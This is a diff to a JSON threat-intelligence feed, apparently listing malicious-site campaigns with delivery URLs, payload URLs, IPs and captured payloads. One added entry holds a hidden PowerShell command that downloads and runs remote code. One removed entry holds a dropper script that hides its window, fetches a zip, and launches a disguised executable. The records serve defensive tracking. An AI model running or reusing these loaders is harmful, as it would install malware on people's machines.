@@ -1,5 +1,25 @@
 [
   {
+    "UrlDomain": "papatty.ir",
+    "DeliveryUrl": [
+      "script.google.com",
+      "codes-veri.beer",
+      "softify.lat"
+    ],
+    "PayloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "171.22.25.49"
+    ],
+    "Related": [],
+    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx4cmw0z0g5h0oml1lsv1muw",
+    "ScannedAt": "2026-12-01T07:01:55.040000+00:00"
+  },
+  {
     "UrlDomain": "sondakikabolu.com.tr",
     "DeliveryUrl": [
       "workbrfr.com",
@@ -9790,24 +9810,5 @@
     ],
     "ReportId": "cmwq2u5k425i10omlw3yitbd5",
     "ScannedAt": "2026-11-21T07:18:51.368000+00:00"
-  },
-  {
-    "UrlDomain": "gaanwala.in",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "77.37.53.220"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Boost Note.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"TlkVMerN.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwq2e5vv25h10oml8yglxi1r",
-    "ScannedAt": "2026-11-21T07:06:25.309000+00:00"
   }
 ]
